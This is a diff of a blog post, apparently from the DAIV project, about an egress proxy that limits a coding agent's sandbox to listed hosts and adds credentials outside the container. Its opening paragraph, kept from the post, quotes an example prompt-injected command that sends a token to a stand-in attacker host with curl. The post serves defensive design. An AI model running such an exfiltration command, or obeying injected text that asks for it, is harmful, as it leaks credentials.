@@ -4,7 +4,6 @@ date: 2026-12-08
 summary: "A coding agent's sandbox reaches the internet only through a proxy that enforces a host list and adds credentials on the way out, so the agent never holds them."
 author: Sandro Rodrigues
 image: egress-policy.png
-draft: true
 ---
 
 An agent that fixes a failing CI job has to run `pip install` or `npm ci`, so its sandbox needs the network. If that sandbox also holds a registry token, one prompt-injected command such as `curl -d "$TOKEN" https://attacker.example` sends the token anywhere. Below is a setup that avoids it, with the code and its limits: the sandbox has no route to the internet except a proxy of its own, the proxy lets through only the hosts you list plus the git host the run pushes to, and it adds credentials to requests on their way out, so they never exist inside the container.
@@ -154,6 +153,6 @@ With several repositories in one session, the main repository's token goes on ev
 
 ## Trying it
 
-The proxy is part of [daiv-sandbox](https://github.com/srtab/daiv-sandbox), which DAIV's Docker Compose setup runs. It needs a CA certificate and key on the sandbox service, which the [deployment reference](https://docs.daivagent.com/dev/reference/env-variables/#deployment-files) covers. Without them, a run whose environment has the network on stops instead of running with an open network.
+The proxy is part of [daiv-sandbox](https://github.com/srtab/daiv-sandbox), which DAIV's Docker Compose setup runs. It needs a CA certificate and key on the sandbox service, which the [deployment reference](https://docs.daivagent.com/latest/reference/env-variables/#deployment-files) covers. Without them, a run whose environment has the network on stops instead of running with an open network.
 
-To see the 403 from the top of this post, go to **Settings** → **Sandbox environments** and create an environment with **Network** **On**, one allowed host such as `pypi.org` set to **Read-only**, and **Unlisted hosts** set to **Deny**. Select that environment in the run composer, and ask the agent to `curl` a host you did not list, other than your git host, such as `example.com`. The [sandbox environments page](https://docs.daivagent.com/dev/features/sandbox-environments/#network-access-and-egress-policy) covers the rest of the form, credentials included.
+To see the 403 from the top of this post, go to **Settings** → **Sandbox environments** and create an environment with **Network** **On**, one allowed host such as `pypi.org` set to **Read-only**, and **Unlisted hosts** set to **Deny**. Select that environment in the run composer, and ask the agent to `curl` a host you did not list, other than your git host, such as `example.com`. The [sandbox environments page](https://docs.daivagent.com/latest/features/sandbox-environments/#network-access-and-egress-policy) covers the rest of the form, credentials included.
